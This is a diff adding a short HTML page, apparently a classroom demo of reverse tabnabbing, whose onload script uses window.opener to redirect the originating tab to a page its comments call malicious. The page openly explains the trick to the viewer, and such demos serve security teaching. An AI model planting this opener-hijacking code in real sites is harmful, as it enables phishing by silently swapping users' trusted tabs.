@@ -1,0 +1,19 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Page B - New Content</title>
+    <script>
+        // As soon as this page loads, it hijacks the previous tab
+        window.onload = function() {
+            if (window.opener) {
+                // Change the original tab (Page A) to the Malicious Page C
+                window.opener.location = "EX1-sen1-PageC.html";
+            }
+        };
+    </script>
+</head>
+<body>
+    <h1>You are now viewing Page B</h1>
+    <p>While you are reading this, your original tab has been changed to Page C!</p>
+</body>
+</html>
